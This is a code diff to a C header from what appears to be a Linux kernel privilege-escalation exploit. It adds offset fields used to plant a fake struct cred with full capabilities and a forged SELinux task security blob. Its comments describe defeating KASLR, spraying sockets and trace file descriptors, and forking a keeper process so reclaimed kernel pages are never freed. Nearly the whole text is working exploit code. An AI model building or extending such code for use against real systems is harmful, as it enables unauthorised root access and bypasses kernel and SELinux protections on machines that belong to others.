@@ -38,6 +38,20 @@ struct ptimer_config {
     uint64_t init_ucounts_off;
     uint64_t init_groups_off;
     uint64_t fullcap;             /* capability word copied into the fake cred */
+    /* Fake-cred field offsets inside struct cred (profile-driven: 6.1
+     * atomic_t usage puts caps at 0x28/security at 0x78; 6.6 atomic_long_t
+     * usage shifts both by 8).  uid also anchors the post-plant uid/euid
+     * repair writes. */
+    uint64_t cred_uid_off;
+    uint64_t cred_caps_off;
+    uint64_t cred_security_off;
+    uint64_t cred_user_off;
+    uint64_t cred_user_ns_off;
+    uint64_t cred_ucounts_off;
+    uint64_t cred_groups_off;
+    uint64_t fake_tsec_off;       /* in-page gap hosting the fake task_security_struct */
+    uint64_t selinux_blob_off;    /* osid/sid (0) or sid/exec_sid (4) inside tsec */
+    uint64_t sys_exit_tp_funcs_off; /* __tracepoint_sys_exit.funcs; 0 = no vr guard */
     int32_t cpu;                  /* trigger CPU (profile recommended_main_cpu) */
 };
 
@@ -52,10 +66,6 @@ int ptimer_write(const struct ptimer_config *config, uint64_t target, int fake);
 
 /* KASLR slide measured by setup (runtime site - profile static site). */
 uint64_t ptimer_slide(void);
-
-/* Fake-credential node address from the last successful fake write (0 when
- * the last write was not a successful fake plant). */
-uint64_t ptimer_last_plant(void);
 
 /* Fork a keeper that inherits the spray sockets/trace fds and never exits,
  * so the reclaimed pages cannot be freed by the exploit process exiting.
